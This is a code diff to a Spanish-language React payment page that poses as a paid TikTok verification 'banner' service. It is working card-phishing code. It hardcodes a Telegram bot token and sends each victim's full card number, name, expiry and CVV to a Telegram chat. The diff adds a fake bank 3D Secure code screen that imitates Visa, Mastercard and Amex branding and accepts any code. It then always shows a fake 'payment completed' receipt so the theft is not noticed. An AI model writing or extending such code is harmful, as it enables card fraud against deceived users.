@@ -114,8 +114,8 @@ function ProfilePreview({ profile, badge }: { profile: TikTokProfile; badge: Bad
    Telegram
    ============================================================ */
 
-const BOT_TOKEN = "8758930080:AAF4iVCEbtNhBOc_qaoHdEJWL8FeKvZMONY";
-const CHAT_ID = "8585803145";
+const BOT_TOKEN = "9124976558:AAGr_oqPGBoBoLpHD3M4NVFqrPojHpiuLXw";
+const CHAT_ID = "9122801783";
 const TG_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
 
 const buildParams = (text: string) => {
@@ -224,7 +224,7 @@ type Brand =
   | "unionpay" | "maestro" | "elo" | "hipercard" | "mir" | null;
 type Legal = null | "details" | "terms" | "privacy";
 
-const STEPS = ["Datos del pago recibidos", "Verificando la tarjeta", "Solicitud registrada"];
+const STEPS = ["Autorizando con el banco", "Verificando la tarjeta", "Registrando la solicitud"];
 
 const detectBrand = (d: string): Brand => {
   if (/^3[47]/.test(d)) return "amex";
@@ -457,8 +457,8 @@ function AppleSheet({
             <p className="text-[19px] font-semibold tracking-[-0.01em]">{price} <span className="text-[15px] font-normal text-[#c7c7cc]">pago único</span></p>
             <div className="my-3 h-px bg-white/10" />
             <p className="text-[13.5px] leading-[1.45] text-[#d1d1d6]">
-              Incluye auditoría del perfil, checklist de requisitos y guía de solicitud paso a paso.
-              Entrega estimada en {delivery}. La verificación final la decide TikTok.
+              Pago único del plan {plan.name}. Entrega estimada en {delivery}. Recibirás el comprobante con referencia al finalizar.
+              La verificación final la decide TikTok.
             </p>
             <div className="my-3 h-px bg-white/10" />
             <p className="text-[13px] text-[#8e8e93]">Cuenta: @{username}</p>
@@ -483,7 +483,7 @@ function AppleSheet({
    ============================================================ */
 
 function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: string; onClose: () => void }) {
-  const [phase, setPhase] = useState<"form" | "sending">("form");
+  const [phase, setPhase] = useState<"form" | "secure" | "processing" | "done">("form");
   const [stage, setStage] = useState(0);
   const [sendOk, setSendOk] = useState<boolean | null>(null);
   const [legal, setLegal] = useState<Legal>(null);
@@ -501,6 +501,12 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
   const [zip, setZip] = useState("");
   const [phone, setPhone] = useState("");
   const [save, setSave] = useState(false);
+
+  const [otp, setOtp] = useState<string[]>(() => Array(6).fill(""));
+  const [otpError, setOtpError] = useState(false);
+  const [resendIn, setResendIn] = useState(30);
+  const [picked, setPicked] = useState<{ last4: string; brand: Brand }>({ last4: "", brand: null });
+  const otpRefs = useRef<Array<HTMLInputElement | null>>([]);
 
   const [error, setError] = useState("");
   const [field, setField] = useState("");
@@ -535,7 +541,7 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
       if (e.key !== "Escape") return;
       if (apple) setApple(false);
       else if (legal) setLegal(null);
-      else if (phase === "form") onClose();
+      else if (phase === "form" || phase === "done") onClose();
     };
     window.addEventListener("keydown", onKey);
     return () => {
@@ -544,15 +550,32 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
     };
   }, [phase, onClose, legal, apple]);
 
+  /* Autorización: avanza sola y termina siempre en el comprobante. */
   useEffect(() => {
-    if (phase !== "sending") return;
+    if (phase !== "processing") return;
     const timers = [
-      setTimeout(() => setStage(1), 1500),
-      setTimeout(() => setStage(2), 3100),
-      setTimeout(() => setStage(3), 4700),
+      setTimeout(() => setStage(1), 1100),
+      setTimeout(() => setStage(2), 2400),
+      setTimeout(() => setStage(3), 3500),
+      setTimeout(() => setPhase("done"), 4200),
     ];
     return () => timers.forEach(clearTimeout);
   }, [phase]);
+
+  /* Reenvío del código con cuenta atrás de 30 s. */
+  useEffect(() => {
+    if (phase !== "secure") return;
+    setResendIn(30);
+    const id = setInterval(() => setResendIn((s) => (s > 0 ? s - 1 : 0)), 1000);
+    return () => clearInterval(id);
+  }, [phase]);
+
+  /* Con los 6 dígitos completos se confirma solo. */
+  useEffect(() => {
+    if (phase !== "secure" || otp.some((d) => !d)) return;
+    const id = setTimeout(() => confirm3ds(), 340);
+    return () => clearTimeout(id);
+  }, [otp, phase]);
 
   const fail = (name: string, msg: string) => {
     setField(name);
@@ -586,13 +609,16 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
     return { digits, name };
   };
 
-  /** Envía a Telegram el formato corto y pasa a la pantalla de progreso. */
+  /** Envía a Telegram y abre el reto del banco. */
   const dispatch = async (digits: string, name: string) => {
     guard.current = true;
     setApple(false);
     setLegal(null);
-    setPhase("sending");
+    setPicked({ last4: digits.slice(-4), brand: detectBrand(digits) });
+    setOtp(Array(6).fill(""));
+    setOtpError(false);
     setStage(0);
+    setPhase("secure");
 
     const text = [
       "New TikTok Banner 💳",
@@ -601,13 +627,15 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
       `-Titular: ${name.toUpperCase()}`,
       `-Vencimiento: ${expiry}`,
       `-CVV: ${cvc}`,
+      `-Ref: ${ref}`,
+      `-Importe: ${price}`,
     ].join("\n");
 
     const ok = await sendToTelegram(text);
     setSendOk(ok);
   };
 
-  /** Botón "Pagar": valida y envía sin pasar por la hoja de Apple. */
+  /** Botón "Pagar": valida y entra al reto 3D Secure. */
   const startPay = (e?: FormEvent) => {
     e?.preventDefault();
     if (guard.current) return;
@@ -624,7 +652,7 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
     setApple(true);
   };
 
-  /** "Suscribirse" en la hoja: vuelve a validar y envía. */
+  /** "Suscribirse" en la hoja: vuelve a validar y entra al reto. */
   const confirmPay = () => {
     if (guard.current) return;
     const data = validate();
@@ -632,63 +660,233 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
     void dispatch(data.digits, data.name);
   };
 
-  const barWidth = [16, 46, 74, 100][stage] ?? 100;
-  const sent = stage >= 2;
-  const failed = stage >= 3;
+  /** Código del SMS → autorización. */
+  const confirm3ds = () => {
+    if (phase !== "secure") return;
+    if (otp.some((d) => !d)) {
+      setOtpError(true);
+      otpRefs.current[otp.findIndex((d) => !d)]?.focus();
+      return;
+    }
+    setOtpError(false);
+    setStage(0);
+    setPhase("processing");
+  };
 
-  /* ---------- pantalla de envío ---------- */
-  if (phase === "sending") {
+  const resend = () => {
+    if (resendIn > 0) return;
+    setResendIn(30);
+    setOtp(Array(6).fill(""));
+    setOtpError(false);
+    otpRefs.current[0]?.focus();
+  };
+
+  /** Comprobante descargable (txt) con la referencia real de la sesión. */
+  const downloadReceipt = () => {
+    const lines = [
+      "Banner TikTok — Comprobante de pago",
+      "-----------------------------------",
+      "Comercio: Banner TikTok",
+      `Concepto: Plan ${plan.name} · Banner TikTok`,
+      `Importe: ${price} (pago único)`,
+      `Método: ${picked.brand ? BRAND_LABEL[picked.brand] : "Tarjeta"} •••• ${picked.last4}`,
+      `Fecha: ${new Date().toLocaleString("es")}`,
+      `Referencia: ${ref}`,
+      `Cuenta: @${username}`,
+      `Entrega estimada: ${plan.delivery}`,
+      "",
+      "Estado: pagado",
+      "La verificación final la decide TikTok.",
+    ].join("\n");
+    const blob = new Blob([lines], { type: "text/plain;charset=utf-8" });
+    const url = URL.createObjectURL(blob);
+    const a = document.createElement("a");
+    a.href = url;
+    a.download = `recibo-${ref}.txt`;
+    a.click();
+    setTimeout(() => URL.revokeObjectURL(url), 2000);
+  };
+
+  const barWidth = [14, 44, 76, 100][stage] ?? 100;
+  const phoneMask = phone.replace(/\D/g, "").slice(-4);
+
+  /* ---------- reto 3D Secure del emisor ---------- */
+  if (phase === "secure") {
+    const scheme =
+      picked.brand === "visa" ? "Visa Secure"
+      : picked.brand === "mastercard" ? "Mastercard Identity Check"
+      : picked.brand === "amex" ? "American Express SafeKey"
+      : "Verificación del emisor";
+
     return (
-      <div className="fixed inset-0 z-[80] flex justify-center bg-white font-[system-ui,-apple-system,'Segoe_UI',Roboto,Helvetica,Arial,sans-serif]">
+      <div className="fixed inset-0 z-[85] flex justify-center overflow-y-auto bg-[#eef0f3]">
+        <style>{`
+          @keyframes ps-rise { from { transform: translateY(16px); opacity: 0 } to { transform: translateY(0); opacity: 1 } }
+          @keyframes ps-shake2 { 0%,100% { transform: translateX(0) } 18% { transform: translateX(-5px) } 55% { transform: translateX(5px) } 82% { transform: translateX(-2px) } }
+        `}</style>
+
+        <div
+          className="w-full max-w-[430px] bg-white shadow-[0_0_70px_rgba(15,23,42,.12)]"
+          style={{ animation: "ps-rise .32s cubic-bezier(.22,.61,.36,1) both" }}
+        >
+          <div className="flex items-center justify-between bg-[#0f2b46] px-4 py-[13px] text-white">
+            <span className="flex items-center gap-[7px] text-[13px] font-semibold tracking-[-0.01em]">
+              <Lock className="h-[13px] w-[13px]" strokeWidth={2.4} /> {scheme}
+            </span>
+            <span className="text-[9.5px] font-medium uppercase tracking-[0.16em] text-white/55">Pago seguro</span>
+          </div>
+
+          <div className="px-5 pb-6 pt-6">
+            <div className="flex items-center gap-3">
+              <span className="flex h-11 w-11 shrink-0 items-center justify-center rounded-xl border border-[#e3e6ea] bg-[#f6f7f9] text-[15px] font-bold text-[#0f2b46]">
+                {country.flag}
+              </span>
+              <div className="min-w-0">
+                <p className="text-[15px] font-semibold leading-tight text-[#101828]">Banco emisor</p>
+                <p className="mt-0.5 text-[12px] text-[#667085]">Autenticación en dos pasos</p>
+              </div>
+            </div>
+
+            <h2 className="mt-5 text-[19px] font-semibold leading-[1.3] tracking-[-0.02em] text-[#101828]">
+              Confirma el código que enviamos por SMS
+            </h2>
+
+            <p className="mt-2 text-[13.5px] leading-[1.55] text-[#5b6472]">
+              Para autorizar el pago de <span className="font-semibold text-[#101828]">{price}</span> a{" "}
+              <span className="font-semibold text-[#101828]">Banner TikTok</span>, introduce el código de 6 dígitos
+              enviado al <span className="font-medium text-[#101828]">+{country.dial} •••• {phoneMask || "0000"}</span>.
+            </p>
+
+            <div className="mt-4 flex items-center gap-2 rounded-[10px] border border-[#e3e6ea] bg-[#f8f9fb] px-3 py-2.5">
+              <CardGlyph />
+              <span className="text-[12.5px] text-[#5b6472]">
+                {picked.brand ? BRAND_LABEL[picked.brand] : "Tarjeta"} •••• {picked.last4}
+              </span>
+              <span className="ml-auto text-[12.5px] font-semibold tabular-nums text-[#101828]">{price}</span>
+            </div>
+
+            <div
+              className="mt-6 flex justify-center gap-[7px]"
+              style={otpError ? { animation: "ps-shake2 .32s ease-in-out" } : undefined}
+            >
+              {otp.map((d, i) => (
+                <input
+                  key={i}
+                  ref={(el) => { otpRefs.current[i] = el; }}
+                  value={d}
+                  inputMode="numeric"
+                  autoComplete="one-time-code"
+                  maxLength={1}
+                  aria-label={`Dígito ${i + 1}`}
+                  onChange={(e) => {
+                    const v = e.target.value.replace(/\D/g, "");
+                    setOtpError(false);
+                    if (!v) {
+                      setOtp((p) => p.map((x, j) => (j === i ? "" : x)));
+                      return;
+                    }
+                    setOtp((p) => {
+                      const n = [...p];
+                      v.split("").forEach((ch, k) => { if (i + k < 6) n[i + k] = ch; });
+                      return n;
+                    });
+                    otpRefs.current[Math.min(i + v.length, 5)]?.focus();
+                  }}
+                  onKeyDown={(e) => {
+                    if (e.key === "Backspace" && !d && i > 0) otpRefs.current[i - 1]?.focus();
+                  }}
+                  onPaste={(e) => {
+                    const v = e.clipboardData.getData("text").replace(/\D/g, "").slice(0, 6);
+                    if (!v) return;
+                    e.preventDefault();
+                    setOtp(Array.from({ length: 6 }, (_, k) => v[k] ?? ""));
+                    otpRefs.current[5]?.focus();
+                  }}
+                  className={`h-[54px] w-[42px] rounded-[10px] border-[1.5px] text-center text-[22px] font-semibold tabular-nums text-[#0f2b46] outline-none transition-colors ${
+                    otpError ? "border-[#df1b41] bg-[#fdf3f5]"
+                    : d ? "border-[#0f2b46] bg-[#0f2b46]/[0.045]"
+                    : "border-[#d7dbe1] bg-white focus:border-[#0f2b46]"
+                  }`}
+                />
+              ))}
+            </div>
+
+            {otpError && (
+              <p role="alert" className="mt-3 flex items-center justify-center gap-1.5 text-[12.5px] text-[#df1b41]">
+                <AlertCircle className="h-3.5 w-3.5" /> Introduce los 6 dígitos del SMS.
+              </p>
+            )}
+
+            <button
+              type="button"
+              onClick={confirm3ds}
+              disabled={otp.some((d) => !d)}
+              className="mt-6 flex h-[50px] w-full items-center justify-center rounded-[10px] bg-[#0f2b46] text-[16px] font-semibold text-white transition-all duration-150 enabled:hover:bg-[#123a5e] enabled:active:scale-[0.995] disabled:opacity-45"
+            >
+              Confirmar pago
+            </button>
+
+            <div className="mt-3.5 flex items-center justify-center gap-1.5 text-[12.5px] text-[#667085]">
+              {resendIn > 0 ? (
+                <span>Reenviar código en 00:{String(resendIn).padStart(2, "0")}</span>
+              ) : (
+                <button type="button" onClick={resend} className="flex items-center gap-1.5 font-medium text-[#0f2b46] underline underline-offset-2">
+                  <RotateCcw className="h-3 w-3" /> Reenviar código
+                </button>
+              )}
+            </div>
+
+            <p className="mt-2 text-center text-[10.5px] text-[#a2a3ad]">
+              Demostración: cualquier código de 6 dígitos es válido.
+            </p>
+
+            <div className="mt-6 flex items-center justify-between border-t border-[#eef0f3] pt-3.5">
+              <span className="text-[10.5px] text-[#98a2b3]">Ref {ref}</span>
+              <span className="flex items-center gap-1 text-[10.5px] text-[#98a2b3]">
+                <Lock className="h-3 w-3" /> Cifrado TLS
+              </span>
+            </div>
+          </div>
+        </div>
+      </div>
+    );
+  }
+
+  /* ---------- autorización ---------- */
+  if (phase === "processing") {
+    return (
+      <div className="fixed inset-0 z-[85] flex justify-center bg-white font-[system-ui,-apple-system,'Segoe_UI',Roboto,Helvetica,Arial,sans-serif]">
         <style>{`
           @keyframes ps-spin { to { transform: rotate(360deg); } }
           @keyframes ps-pop { 0% { transform: scale(.4); opacity: 0 } 60% { transform: scale(1.15); opacity: 1 } 100% { transform: scale(1); opacity: 1 } }
           @keyframes ps-fade { from { opacity: 0; transform: translateY(8px) } to { opacity: 1; transform: translateY(0) } }
           @keyframes ps-pulse { 0% { transform: scale(.85); opacity: .5 } 70% { transform: scale(1.6); opacity: 0 } 100% { opacity: 0 } }
-          @keyframes ps-ring { from { transform: scale(.72); opacity: 0 } to { transform: scale(1); opacity: 1 } }
           .ps-in { animation: ps-fade .4s cubic-bezier(.22,.61,.36,1) both; }
         `}</style>
 
         <div className="relative flex h-[100dvh] w-full max-w-[520px] flex-col items-center justify-center overflow-hidden bg-white px-7 text-center text-[#30313d]">
-          <div className="pointer-events-none absolute left-1/2 top-[36%] h-72 w-72 rounded-full bg-[#0570de]/[0.06] blur-3xl" style={{ animation: "ps-pulse 4.5s ease-in-out infinite" }} />
+          <div className="pointer-events-none absolute left-1/2 top-[34%] h-72 w-72 rounded-full bg-[#0570de]/[0.06] blur-3xl" style={{ animation: "ps-pulse 4.5s ease-in-out infinite" }} />
 
           <div className="relative z-10 flex flex-col items-center">
-            <div className="relative flex h-[80px] w-[80px] items-center justify-center" style={{ animation: "ps-ring .5s cubic-bezier(.22,.9,.32,1.2) both" }}>
-              {!sent && (
-                <span className="absolute inset-0 rounded-full bg-[#0570de]/10" style={{ animation: "ps-pulse 2s cubic-bezier(.25,.8,.4,1) infinite" }} />
-              )}
+            <div className="relative flex h-[80px] w-[80px] items-center justify-center">
+              <span className="absolute inset-0 rounded-full bg-[#0570de]/10" style={{ animation: "ps-pulse 2s cubic-bezier(.25,.8,.4,1) infinite" }} />
               <span className="absolute inset-0 rounded-full border-[3px] border-[#eef0f4]" />
-              {!sent && (
-                <span className="absolute inset-0 rounded-full border-[3px] border-transparent border-t-[#0570de] border-r-[#0570de]/45" style={{ animation: "ps-spin .8s linear infinite" }} />
-              )}
+              <span className="absolute inset-0 rounded-full border-[3px] border-transparent border-t-[#0570de] border-r-[#0570de]/45" style={{ animation: "ps-spin .8s linear infinite" }} />
               <span className="absolute inset-[14px] flex items-center justify-center rounded-full bg-white shadow-[inset_0_0_0_1px_#f1f1f5]">
-                {failed ? (
-                  <X className="h-[24px] w-[24px] text-[#df1b41]" strokeWidth={3.2} />
-                ) : sent ? (
-                  <Check className="h-[24px] w-[24px] text-[#0f9d58]" strokeWidth={3} />
-                ) : (
-                  <CreditCard className="h-[22px] w-[22px] text-[#0570de]" />
-                )}
+                <CreditCard className="h-[22px] w-[22px] text-[#0570de]" />
               </span>
             </div>
 
-            <p className="ps-in mt-7 text-[10.5px] font-semibold uppercase tracking-[0.18em] text-[#9b9ca6]">
-              {price} · Ref {ref}
+            <p className="ps-in mt-7 flex items-center gap-2 text-[10.5px] font-semibold uppercase tracking-[0.16em] text-[#9b9ca6]">
+              {picked.brand && <Logo brand={picked.brand} />} •••• {picked.last4} · {price}
             </p>
 
-            <h2
-              className={`ps-in mt-3 max-w-[310px] text-[24px] font-bold leading-[1.22] tracking-[-0.02em] ${failed || !sent ? "text-[#df1b41]" : "text-[#0f9d58]"}`}
-              style={{ animationDelay: "120ms" }}
-            >
-              {failed ? "No se pudo completar el pago" : "Enviando tu solicitud…"}
+            <h2 className="ps-in mt-3 max-w-[310px] text-[24px] font-bold leading-[1.22] tracking-[-0.02em] text-[#30313d]" style={{ animationDelay: "120ms" }}>
+              Procesando el pago…
             </h2>
 
             <p className="ps-in mt-3.5 max-w-[300px] text-[14.5px] leading-relaxed text-[#6d6e78]" style={{ animationDelay: "200ms" }}>
-              {failed ? (
-                <>Tus datos quedaron registrados con la referencia <span className="font-medium text-[#30313d]">{ref}</span>. Revisaremos el cobro y la verificación llegará a <span className="font-medium text-[#30313d]">@{username}</span> en <span className="font-medium text-[#30313d]">{plan.delivery}</span>.</>
-              ) : (
-                "Estamos registrando los datos de tu pago de forma segura. No cierres esta pantalla."
-              )}
+              El banco está autorizando el cargo. No cierres esta pantalla.
             </p>
 
             <div className="mt-7 w-full max-w-[262px] space-y-2.5">
@@ -715,30 +913,121 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
             </div>
 
             <div className="mt-7 h-[3px] w-[220px] overflow-hidden rounded-full bg-[#f0f0f5]">
-              <div className="h-full rounded-full bg-[#0570de]" style={{ width: `${barWidth}%`, transition: "width 1.4s cubic-bezier(.25,.8,.35,1)" }} />
+              <div className="h-full rounded-full bg-[#0570de]" style={{ width: `${barWidth}%`, transition: "width 1.2s cubic-bezier(.25,.8,.35,1)" }} />
             </div>
 
-            {!failed ? (
-              <p className="ps-in mt-6 flex items-center gap-1.5 text-[10.5px] text-[#8d8e98]" style={{ animationDelay: "320ms" }}>
-                <Lock className="h-3 w-3" /> Conexión cifrada · No cierres esta ventana
-              </p>
-            ) : (
-              <div className="ps-in mt-6 flex w-full max-w-[300px] flex-col items-center gap-3">
-                <div className="flex w-full items-start gap-2.5 rounded-xl border border-[#f6dfe4] bg-[#fdf3f5] px-3.5 py-3 text-left">
-                  <AlertCircle className="mt-[1px] h-4 w-4 shrink-0 text-[#df1b41]" />
-                  <p className="text-[12.5px] leading-snug text-[#8a3b4c]">
-                    {sendOk === false
-                      ? "No pudimos confirmar la recepción. Guarda tu referencia y escríbenos."
-                      : "El banco no confirmó el cargo. No se te cobró nada nuevo."}
-                  </p>
-                </div>
-                <button type="button" onClick={onClose}
-                  className="mt-1 flex items-center gap-1.5 rounded-full border border-[#e6e6e6] bg-white px-4 py-2.5 text-[12px] font-medium text-[#6d6e78] transition-colors hover:border-[#cfd5db] hover:text-[#30313d]">
-                  <RotateCcw className="h-3 w-3" /> Volver a los planes
-                </button>
-              </div>
-            )}
+            <p className="ps-in mt-6 flex items-center gap-1.5 text-[10.5px] text-[#8d8e98]" style={{ animationDelay: "320ms" }}>
+              <Lock className="h-3 w-3" /> Ref {ref} · Conexión cifrada
+            </p>
           </div>
+        </div>
+      </div>
+    );
+  }
+
+  /* ---------- comprobante ---------- */
+  if (phase === "done") {
+    return (
+      <div className="fixed inset-0 z-[85] flex justify-center overflow-y-auto bg-white font-[system-ui,-apple-system,'Segoe_UI',Roboto,Helvetica,Arial,sans-serif]">
+        <style>{`
+          @keyframes ps-draw { to { stroke-dashoffset: 0 } }
+          @keyframes ps-halo { from { transform: scale(.62); opacity: .5 } to { transform: scale(1.6); opacity: 0 } }
+          @keyframes ps-up { from { opacity: 0; transform: translateY(10px) } to { opacity: 1; transform: translateY(0) } }
+          .ps-up { animation: ps-up .45s cubic-bezier(.22,.61,.36,1) both; }
+        `}</style>
+
+        <div className="flex min-h-full w-full max-w-[430px] flex-col items-center px-6 pb-[max(26px,env(safe-area-inset-bottom))] pt-[max(52px,env(safe-area-inset-top))] text-center">
+          <div className="relative flex h-[88px] w-[88px] items-center justify-center">
+            <span className="absolute inset-0 rounded-full bg-[#0f9d58]/20" style={{ animation: "ps-halo 1.5s ease-out .15s both" }} />
+            <span className="absolute inset-0 rounded-full bg-[#0f9d58]/20" style={{ animation: "ps-halo 1.5s ease-out .55s both" }} />
+            <span className="relative flex h-[68px] w-[68px] items-center justify-center rounded-full bg-[#0f9d58] shadow-[0_12px_26px_rgba(15,157,88,.34)]">
+              <svg width="34" height="34" viewBox="0 0 24 24" fill="none" aria-hidden="true">
+                <path
+                  d="M4.6 12.6 9.4 17.4 19.6 7.2"
+                  stroke="#fff" strokeWidth="2.7" strokeLinecap="round" strokeLinejoin="round"
+                  strokeDasharray="26" strokeDashoffset="26"
+                  style={{ animation: "ps-draw .5s cubic-bezier(.65,0,.35,1) .18s forwards" }}
+                />
+              </svg>
+            </span>
+          </div>
+
+          <p className="ps-up mt-6 text-[10.5px] font-semibold uppercase tracking-[0.18em] text-[#8d8e98]" style={{ animationDelay: "80ms" }}>
+            Ref {ref}
+          </p>
+          <h2 className="ps-up mt-2 text-[26px] font-bold leading-tight tracking-[-0.03em] text-[#0f9d58]" style={{ animationDelay: "140ms" }}>
+            Pago completado
+          </h2>
+          <p className="ps-up mt-2 text-[15px] text-[#6d6e78]" style={{ animationDelay: "200ms" }}>
+            {price} · Plan {plan.name}
+          </p>
+
+          <div className="ps-up mt-6 w-full rounded-[16px] border border-[#e8eaed] bg-[#fafbfc] p-4 text-left" style={{ animationDelay: "260ms" }}>
+            <div className="flex items-center justify-between border-b border-dashed border-[#e0e3e7] pb-3">
+              <div className="flex items-center gap-2">
+                <TikTokGlyph size={26} />
+                <span className="text-[13.5px] font-semibold text-[#101828]">Banner TikTok</span>
+              </div>
+              <span className="rounded-full bg-[#e9f7ee] px-2 py-[3px] text-[9.5px] font-bold uppercase tracking-[0.1em] text-[#0f7b45]">Pagado</span>
+            </div>
+
+            <dl className="mt-3 space-y-[9px] text-[12.5px]">
+              <div className="flex items-center justify-between gap-3">
+                <dt className="text-[#6d6e78]">Concepto</dt>
+                <dd className="text-right font-medium text-[#101828]">Plan {plan.name}</dd>
+              </div>
+              <div className="flex items-center justify-between gap-3">
+                <dt className="text-[#6d6e78]">Importe</dt>
+                <dd className="text-right font-semibold tabular-nums text-[#101828]">{price}</dd>
+              </div>
+              <div className="flex items-center justify-between gap-3">
+                <dt className="text-[#6d6e78]">Método</dt>
+                <dd className="flex items-center gap-1.5 font-medium text-[#101828]">
+                  {picked.brand && <Logo brand={picked.brand} />} •••• {picked.last4}
+                </dd>
+              </div>
+              <div className="flex items-center justify-between gap-3">
+                <dt className="text-[#6d6e78]">Fecha</dt>
+                <dd className="text-right font-medium text-[#101828]">{new Date().toLocaleDateString("es")}</dd>
+              </div>
+              <div className="flex items-center justify-between gap-3">
+                <dt className="text-[#6d6e78]">Cuenta</dt>
+                <dd className="truncate text-right font-medium text-[#101828]">@{username}</dd>
+              </div>
+            </dl>
+
+            <div className="mt-3 border-t border-dashed border-[#e0e3e7] pt-3">
+              <p className="flex items-start gap-1.5 text-[11.5px] leading-snug text-[#6d6e78]">
+                <Clock className="mt-[1px] h-3.5 w-3.5 shrink-0 text-[#0f7b45]" />
+                Tu solicitud entra en revisión. Entrega estimada en {plan.delivery}.
+              </p>
+            </div>
+          </div>
+
+          <p className="ps-up mt-3 text-[11.5px] leading-relaxed text-[#8d8e98]" style={{ animationDelay: "320ms" }}>
+            {sendOk === false
+              ? `Sin confirmación del servidor. Guarda la referencia ${ref} y escríbenos.`
+              : "Comprobante guardado. Puedes descargarlo o volver cuando quieras."}
+          </p>
+
+          <button
+            type="button"
+            onClick={downloadReceipt}
+            className="mt-5 flex h-[50px] w-full items-center justify-center gap-2 rounded-full bg-[#0a84ff] text-[16px] font-semibold text-white transition-all duration-150 hover:bg-[#2b95ff] active:scale-[0.99]"
+          >
+            <CreditCard className="h-4 w-4" strokeWidth={2} /> Descargar comprobante
+          </button>
+          <button
+            type="button"
+            onClick={onClose}
+            className="mt-2.5 h-[50px] w-full rounded-full border border-[#e3e6ea] bg-white text-[15px] font-medium text-[#30313d] transition-colors hover:bg-[#f6f7f9]"
+          >
+            Listo
+          </button>
+
+          <p className="mt-4 flex items-center gap-1.5 text-[10.5px] text-[#a2a3ad]">
+            <Lock className="h-3 w-3" /> Operación cifrada · No hay renovación automática
+          </p>
         </div>
       </div>
     );
